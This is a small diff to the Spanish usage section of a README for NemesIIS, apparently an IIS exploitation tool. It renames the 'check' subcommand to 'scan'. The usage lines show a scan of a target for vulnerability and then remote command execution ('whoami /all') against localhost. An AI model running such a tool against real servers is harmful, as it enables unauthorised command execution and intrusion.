@@ -20,7 +20,7 @@
 ## ⚙️ Modo de uso:
 ```bash
 # 1) Verificar que el objetivo es vulnerable y descubrir el candidato
-python3 NemesIIS.py check --target http://127.0.0.1
+python3 NemesIIS.py scan --target http://127.0.0.1
 
 # 2) Ejecutar un comando (usa la caché del paso 1)
 python3 NemesIIS.py exec --target http://127.0.0.1 --cmd "whoami /all"
